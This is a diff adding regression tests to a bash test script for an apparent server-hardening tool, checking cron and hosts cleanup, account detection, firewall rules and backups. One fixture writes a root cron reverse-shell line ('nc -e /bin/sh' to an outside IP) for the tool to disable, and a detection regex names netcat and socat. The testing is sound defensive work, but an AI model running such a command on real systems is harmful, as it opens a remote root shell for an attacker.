@@ -171,5 +171,56 @@ else
   fail "Roundcube DSN regex catches active mode=0646"
 fi
 
+# 11. v2.13.0 regression tests
+assert_eq "normalize_list preserves apostrophe" "bob's alice charlie" "$(normalize_list "bob's, alice,  charlie")"
+
+f_cron="$TMPDIR_TEST/crontab"
+printf '* * * * * root nc -e /bin/sh 1.2.3.4 4444\n' > "$f_cron"
+re_susp_t='(\bnc\b|nc\.traditional|\bncat\b|\bnetcat\b|\bsocat\b)'
+hits_t="$(grep -nE "$re_susp_t" "$f_cron" || true)"
+comment_hits "$f_cron" "$hits_t"
+assert_eq "comment_hits disables \\b nc cron line" "# DISABLED-BY-CCP: * * * * * root nc -e /bin/sh 1.2.3.4 4444" "$(cat "$f_cron")"
+
+f_bs="$TMPDIR_TEST/hosts_bs"
+printf '1.2.3.4 evil\\host\n' > "$f_bs"
+comment_exact "$f_bs" '1.2.3.4 evil\host'
+assert_eq "comment_exact handles backslash safely" '# DISABLED-BY-CCP: 1.2.3.4 evil\host' "$(cat "$f_bs")"
+
+is_human_account 1000 /bin/bash 1000 && pass "is_human_account accepts UID 1000" || fail "is_human_account accepts UID 1000"
+is_human_account 70000 /bin/bash 1000 && pass "is_human_account accepts login UID 70000" || fail "is_human_account accepts login UID 70000"
+is_human_account 65534 /usr/sbin/nologin 1000 && fail "is_human_account rejects nobody 65534" || pass "is_human_account rejects nobody 65534"
+is_human_account 70000 /usr/sbin/nologin 1000 && fail "is_human_account rejects nologin UID 70000" || pass "is_human_account rejects nologin UID 70000"
+
+ufw_rule_expected "ufw allow 22/tcp" "22/tcp 80/tcp 443/tcp" && pass "ufw_rule_expected accepts 22/tcp" || fail "ufw_rule_expected accepts 22/tcp"
+ufw_rule_expected "ufw allow 80,443/tcp" "22/tcp 80/tcp 443/tcp" && pass "ufw_rule_expected accepts 80,443/tcp" || fail "ufw_rule_expected accepts 80,443/tcp"
+ufw_rule_expected "ufw allow 2222/tcp" "22/tcp 80/tcp" && fail "ufw_rule_expected rejects 2222/tcp when 22 allowed" || pass "ufw_rule_expected rejects 2222/tcp when 22 allowed"
+
+for _pp in python3 apt sudo; do
+  if [[ "$_pp" =~ $PROTECTED_PKG_RE ]]; then
+    pass "PROTECTED_PKG_RE matches $_pp"
+  else
+    fail "PROTECTED_PKG_RE matches $_pp"
+  fi
+done
+for _pp in python3-impacket aptitude; do
+  if [[ "$_pp" =~ $PROTECTED_PKG_RE ]]; then
+    fail "PROTECTED_PKG_RE excludes $_pp"
+  else
+    pass "PROTECTED_PKG_RE excludes $_pp"
+  fi
+done
+
+f_exist="$TMPDIR_TEST/existing_file"
+printf 'keep-me\n' > "$f_exist"
+_STAGE_QUIET=0
+: > "$MANIFEST"
+record_created_file "$f_exist"
+_STAGE_QUIET=1
+if grep -q '^FILE	' "$MANIFEST" && ! grep -q '^CREATED	' "$MANIFEST"; then
+  pass "record_created_file backs up existing file as FILE"
+else
+  fail "record_created_file backs up existing file as FILE (got: $(cat "$MANIFEST"))"
+fi
+
 echo "=== Summary: PASS=$PASS | FAIL=$FAIL ==="
 [[ $FAIL -eq 0 ]]
